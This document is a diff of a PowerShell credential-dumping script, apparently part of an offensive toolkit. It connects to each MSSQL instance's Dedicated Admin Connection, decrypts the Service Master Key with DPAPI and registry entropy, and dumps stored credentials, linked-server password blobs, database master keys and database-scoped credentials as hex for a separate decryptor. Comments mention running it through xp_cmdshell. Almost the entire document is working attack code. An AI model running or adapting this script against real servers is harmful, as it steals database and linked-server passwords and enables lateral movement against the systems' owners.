@@ -1,168 +1,119 @@
+# Collects the raw material needed to recover MSSQL stored secrets. The crypto is
+# split in two: the Service Master Key (SMK) is a DPAPI blob that can only be
+# decrypted on the host (DPAPI master key is local), so that step stays here; the
+# symmetric decryption of each secret with the SMK is done by the Python module.
+#
+# This script therefore only:
+#   1. reaches each instance's Dedicated Admin Connection (DAC, loopback only),
+#   2. DPAPI-unprotects the SMK to get the Service Key,
+#   3. prints the Service Key and every encrypted secret as hex.
+#
+# Output lines (fields are space-separated, every field hex-encoded so names with
+# spaces survive the xp_cmdshell pipe; '-' means an empty field):
+#   INST <instance> <servicekey>
+#   CRED <instance> <name> <identity> <imageval>
+#   LINK <instance> <srvname> <login> <pwdhash>
+#   DMK  <instance> <database> <dmk_eskm>            (DMK encrypted by the SMK)
+#   DSC  <instance> <database> <name> <identity> <imageval>  (database-scoped credential)
+#   SKIP <instance> <reason>
+
 Add-Type -AssemblyName System.Security
-Add-Type -AssemblyName System.Core
+
+function Hex([byte[]]$b) { if ($b -and $b.Length) { -join ($b | ForEach-Object { $_.ToString('x2') }) } else { '-' } }
+function HexStr([string]$s) { if ([string]::IsNullOrEmpty($s)) { '-' } else { Hex ([System.Text.Encoding]::UTF8.GetBytes($s)) } }
 
 $ComputerName = $env:COMPUTERNAME
 $SqlInstances = (Get-ItemProperty -Path 'HKLM:\SOFTWARE\Microsoft\Microsoft SQL Server' -Name InstalledInstances).InstalledInstances
 
-$Results = New-Object System.Data.DataTable
-$Results.Columns.Add("Instance") | Out-Null
-$Results.Columns.Add("Credential") | Out-Null
-$Results.Columns.Add("User") | Out-Null
-$Results.Columns.Add("Password") | Out-Null
+foreach ($InstanceName in $SqlInstances) {
+    $iHex = HexStr $InstanceName
 
-foreach ($InstanceName in $SqlInstances) {    
-    if ($InstanceName -eq "MSSQLSERVER") {
-        $ConnString = "Server=ADMIN:$ComputerName\;Trusted_Connection=True"
-    }
-    else {
-        $ConnString = "Server=ADMIN:$ComputerName\$InstanceName;Trusted_Connection=True"
-    }
+    # Connect to THIS specific instance over shared memory (lpc:), so the SMK, the
+    # DAC port and the registry entropy all belong to the same instance (a generic
+    # 127.0.0.1 connection would mix instances on a multi-instance host).
+    if ($InstanceName -eq "MSSQLSERVER") { $DiscoverString = "Server=lpc:$ComputerName;Trusted_Connection=True" }
+    else { $DiscoverString = "Server=lpc:$ComputerName\$InstanceName;Trusted_Connection=True" }
 
-    $Conn = New-Object System.Data.SqlClient.SqlConnection($ConnString)
+    # The DAC rarely listens on the default port 1434 (it uses a dynamic port, and
+    # the "ADMIN:" prefix only finds it through SQL Browser). We read the DAC port
+    # from the loopback TSQL listener, then connect straight to it: that is a local
+    # DAC session, so no "remote admin connections" needs to be enabled.
+    try {
+        $Discover = New-Object System.Data.SqlClient.SqlConnection($DiscoverString)
+        $Discover.Open()
+        $DacPort = (New-Object System.Data.SqlClient.SqlCommand("SELECT TOP 1 port FROM sys.dm_tcp_listener_states WHERE is_ipv4 = 1 AND ip_address = '127.0.0.1'", $Discover)).ExecuteScalar()
+        $Discover.Close()
+    }
+    catch { Write-Output "SKIP $iHex $(HexStr ("Instance '" + $InstanceName + "' is not reachable, skipping."))"; continue }
+
+    if (-not $DacPort) { Write-Output "SKIP $iHex $(HexStr ("No loopback DAC listener for instance '" + $InstanceName + "', skipping."))"; continue }
 
     try {
+        $Conn = New-Object System.Data.SqlClient.SqlConnection("Server=tcp:127.0.0.1,$DacPort;Trusted_Connection=True")
         $Conn.Open()
     }
-    catch {
-        Write-Warning "Couldn't open DAC connection: $($_.Exception.Message)"
-        continue
-    }
+    catch { Write-Output "SKIP $iHex $(HexStr ("Couldn't open DAC on instance '" + $InstanceName + "' (port " + $DacPort + "), skipping."))"; continue }
 
-    $SqlCmd = "SELECT substring(crypt_property,9,len(crypt_property)-8) FROM sys.key_encryptions WHERE key_id=102 AND (thumbprint=0x03 OR thumbprint=0x0300000001)"
-    $Cmd = New-Object System.Data.SqlClient.SqlCommand($SqlCmd,$Conn)
-    $SmkBytes = $Cmd.ExecuteScalar()
+    # Read the machine-DPAPI copy of the SMK (strip the 8-byte SQL header) and
+    # unprotect it with the instance entropy to obtain the Service Key.
+    $reader = (New-Object System.Data.SqlClient.SqlCommand("SELECT crypt_property FROM sys.key_encryptions WHERE key_id=102 AND thumbprint=0x0300000001", $Conn)).ExecuteReader()
+    if (-not $reader.Read()) { $reader.Close(); $Conn.Close(); Write-Output "SKIP $iHex $(HexStr 'No Service Master Key found, skipping.')"; continue }
+    [byte[]]$Smk = $reader["crypt_property"]
+    $reader.Close()
+    $Smk = $Smk[8..($Smk.Length - 1)]
 
-    $RegPath = (Get-ItemProperty "HKLM:\SOFTWARE\Microsoft\Microsoft SQL Server\Instance Names\sql").$InstanceName
+    $RegPath = (Get-ItemProperty "HKLM:\SOFTWARE\Microsoft\Microsoft SQL Server\Instance Names\SQL").$InstanceName
     [byte[]]$Entropy = (Get-ItemProperty "HKLM:\SOFTWARE\Microsoft\Microsoft SQL Server\$RegPath\Security").Entropy
 
-    $ServiceKey = [System.Security.Cryptography.ProtectedData]::Unprotect(
-        $SmkBytes,
-        $Entropy,
-        [System.Security.Cryptography.DataProtectionScope]::LocalMachine
-    )
-
-    if ($ServiceKey.Length -eq 16) {
-        $Decryptor = New-Object System.Security.Cryptography.TripleDESCryptoServiceProvider
-        $IvLen = 8
-    }
-    elseif ($ServiceKey.Length -eq 32) {
-        $Decryptor = New-Object System.Security.Cryptography.AesCryptoServiceProvider
-        $IvLen = 16
-    }
-    else {
-        Write-Warning "Unknown key size: $($ServiceKey.Length)"
-        $Conn.Close()
-        continue
-    }
-
-    $SqlCmd = @"
-SELECT
-    name,
-    credential_identity,
-    substring(imageval,5,$IvLen) iv,
-    substring(imageval,$($IvLen+5),len(imageval)-$($IvLen+4)) pass
-FROM sys.credentials cred
-INNER JOIN sys.sysobjvalues obj
-    ON cred.credential_id=obj.objid
-WHERE valclass=28
-AND valnum=2
-"@
-
-    $Cmd = New-Object System.Data.SqlClient.SqlCommand($SqlCmd, $Conn)
-    $Reader = $Cmd.ExecuteReader()
-
-    $Dt = New-Object System.Data.DataTable
-    $Dt.Load($Reader)
-
-    foreach ($Login in $Dt) {
-
-        $Decryptor.Padding = "None"
-        $Decrypt = $Decryptor.CreateDecryptor($ServiceKey,$Login.iv)
-
-        $Stream = New-Object System.IO.MemoryStream (,$Login.pass)
-        $Crypto = New-Object System.Security.Cryptography.CryptoStream $Stream,$Decrypt,"Write"
-
-        $Crypto.Write($Login.pass,0,$Login.pass.Length)
-
-        [byte[]]$Decrypted = $Stream.ToArray()
-
-        $Encoding = New-Object System.Text.UnicodeEncoding
-
-        $i = 8
-        foreach ($b in $Decrypted) {
-            if (
-                ($Decrypted[$i] -ne 0 -and $Decrypted[$i+1] -ne 0) -or
-                ($i -eq $Decrypted.Length)
-            ) {
-                $i--
-                break
-            }
-            $i++
-        }
-
-        $Decrypted = $Decrypted[8..$i]
-        $Password = $Encoding.GetString($Decrypted)
-
-        $Results.Rows.Add(
-            $InstanceName,
-            $Login.name,
-            $Login.credential_identity,
-            $Password
-        ) | Out-Null
-    }
-
-$SqlCmd = @'
-SELECT
-    srv.srvname AS LinkedServer,
-    ls.name AS LoginName,
-    SUBSTRING(ls.pwdhash,5,8000) AS PasswordImage
-FROM master.sys.syslnklgns ls
-INNER JOIN master.sys.sysservers srv
-    ON ls.srvid = srv.srvid
-WHERE LEN(ls.pwdhash) > 0
-'@
-
-$Cmd = New-Object System.Data.SqlClient.SqlCommand($SqlCmd,$Conn)
-
-$LinkedTable = New-Object System.Data.DataTable
-$LinkedTable.Load($Cmd.ExecuteReader())
-
-
-foreach ($Linked in $LinkedTable) {
     try {
-
-        [byte[]]$IV = $Linked.PasswordImage[0..($IvLen-1)]
-        [byte[]]$EncryptedPassword = $Linked.PasswordImage[$IvLen..($Linked.PasswordImage.Length-1)]
-        $Decryptor.Padding = "None"
-        $Decrypt = $Decryptor.CreateDecryptor($ServiceKey, $IV)
-        $Memory = New-Object System.IO.MemoryStream
-        $Crypto = New-Object System.Security.Cryptography.CryptoStream(
-            $Memory,
-            $Decrypt,
-            [System.Security.Cryptography.CryptoStreamMode]::Write
-        )
-
-        $Crypto.Write($EncryptedPassword, 0, $EncryptedPassword.Length)
-        $Crypto.FlushFinalBlock()
-        [byte[]]$ClearPassword = $Memory.ToArray()
-        $Length = [BitConverter]::ToInt16($ClearPassword, 6)
-        $PasswordBytes = $ClearPassword[8..(7+$Length)]
-        $Password = (New-Object System.Text.UnicodeEncoding
-        ).GetString($PasswordBytes)
-
-        $Results.Rows.Add(
-            $InstanceName,
-            "LinkedServer: $($Linked.LinkedServer)",
-            $Linked.LoginName,
-            $Password
-        ) | Out-Null
-
+        $ServiceKey = [System.Security.Cryptography.ProtectedData]::Unprotect($Smk, $Entropy, [System.Security.Cryptography.DataProtectionScope]::LocalMachine)
     }
-    catch {
-        Write-Warning "Couldn't decipher linked server credentials: $($Linked.LinkedServer)"
+    catch { $Conn.Close(); Write-Output "SKIP $iHex $(HexStr ("Couldn't decrypt the Service Master Key for '" + $InstanceName + "', skipping."))"; continue }
+
+    Write-Output "INST $iHex $(Hex $ServiceKey)"
+
+    # sql credentials
+    $cr = (New-Object System.Data.SqlClient.SqlCommand("SELECT c.name, c.credential_identity, ov.imageval FROM sys.credentials c JOIN sys.sysobjvalues ov ON c.credential_id = ov.objid WHERE ov.valclass = 28 AND ov.valnum = 2", $Conn)).ExecuteReader()
+    while ($cr.Read()) {
+        Write-Output "CRED $iHex $(HexStr ([string]$cr['name'])) $(HexStr ([string]$cr['credential_identity'])) $(Hex ([byte[]]$cr['imageval']))"
     }
+    $cr.Close()
+
+    # linked server logins
+    $ls = (New-Object System.Data.SqlClient.SqlCommand("SELECT srv.srvname, l.name, l.pwdhash FROM master.sys.syslnklgns l JOIN master.sys.sysservers srv ON l.srvid = srv.srvid WHERE LEN(l.pwdhash) > 0", $Conn)).ExecuteReader()
+    while ($ls.Read()) {
+        Write-Output "LINK $iHex $(HexStr ([string]$ls['srvname'])) $(HexStr ([string]$ls['name'])) $(Hex ([byte[]]$ls['pwdhash']))"
     }
+    $ls.Close()
+
+    # database-scoped credentials: the secret lives in each database and is protected
+    # by that database's master key (DMK), which is itself encrypted by the SMK (its
+    # ESKM copy). We walk the databases on the SAME DAC connection (the DAC allows a
+    # single connection), emitting the DMK blob and the scoped secrets for Python to
+    # chain-decrypt (ServiceKey -> DMK -> secret).
+    $dbReader = (New-Object System.Data.SqlClient.SqlCommand("SELECT name FROM sys.databases WHERE state_desc = 'ONLINE' AND database_id <> 2", $Conn)).ExecuteReader()
+    $Databases = @()
+    while ($dbReader.Read()) { $Databases += [string]$dbReader['name'] }
+    $dbReader.Close()
+
+    foreach ($Database in $Databases) {
+        try { $Conn.ChangeDatabase($Database) } catch { continue }
+
+        $sc = (New-Object System.Data.SqlClient.SqlCommand("SELECT cc.name, cc.credential_identity, ov.imageval FROM sys.database_scoped_credentials cc JOIN sys.sysobjvalues ov ON ov.objid = cc.credential_id WHERE ov.valclass = 28 AND ov.valnum = 2", $Conn)).ExecuteReader()
+        $Scoped = @()
+        while ($sc.Read()) { $Scoped += , @([string]$sc['name'], [string]$sc['credential_identity'], (Hex ([byte[]]$sc['imageval']))) }
+        $sc.Close()
+        if ($Scoped.Count -eq 0) { continue }
+
+        $dmk = (New-Object System.Data.SqlClient.SqlCommand("SELECT TOP 1 crypt_property FROM sys.key_encryptions WHERE key_id = 101 AND crypt_type = 'ESKM'", $Conn)).ExecuteReader()
+        $DmkHex = '-'
+        if ($dmk.Read()) { $DmkHex = Hex ([byte[]]$dmk['crypt_property']) }
+        $dmk.Close()
+
+        $dHex = HexStr $Database
+        Write-Output "DMK $iHex $dHex $DmkHex"
+        foreach ($s in $Scoped) { Write-Output "DSC $iHex $dHex $(HexStr $s[0]) $(HexStr $s[1]) $($s[2])" }
+    }
+
     $Conn.Close()
 }
-
-$Results | Format-Table -AutoSize
